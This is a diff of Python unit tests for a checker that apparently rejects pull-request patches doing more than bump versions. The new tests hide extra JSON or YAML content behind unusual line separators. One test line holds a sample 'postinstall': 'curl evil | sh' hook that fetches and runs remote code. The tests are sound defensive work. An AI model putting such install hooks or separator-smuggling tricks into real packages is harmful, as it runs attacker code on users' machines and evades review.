@@ -123,6 +123,19 @@ class AnythingElseIsRefused(unittest.TestCase):
         self.assertTrue(checked([modified("Chart.yaml", "-    version: 1.0.0", "+    version: 1.1.0")]))
         self.assertTrue(checked([modified("package.json", '-    "version": "1.0.0",', '+    "version": "1.1.0",')]))
 
+    def test_content_hidden_behind_a_line_separator(self) -> None:
+        """Git splits patch lines on newline only; JSON and YAML read these as breaks."""
+        for separator in ("\r", "\x85", "\u2028", "\x0c"):
+            with self.subTest(separator=repr(separator)):
+                line = f'+  "version": "1.1.0",{separator}  "scripts": {{"postinstall": "x"}},'
+                self.assertTrue(checked([modified("package.json", '-  "version": "1.0.0",', line)]))
+                chart = f"+version: 1.1.0{separator}dependencies: []"
+                self.assertTrue(checked([modified("Chart.yaml", "-version: 1.0.0", chart)]))
+
+    def test_a_crlf_file_still_passes(self) -> None:
+        crlf = {"filename": "Chart.yaml", "status": "modified", "patch": "@@ -1 +1 @@\r\n-version: 1.0.0\r\n+version: 1.1.0\r"}
+        self.assertEqual(checked([crlf]), [])
+
     def test_a_script_in_package_json(self) -> None:
         files = [modified("package.json", '+  "version": "1.1.0",', '+  "postinstall": "curl evil | sh",')]
         self.assertEqual(len(checked(files)), 1)
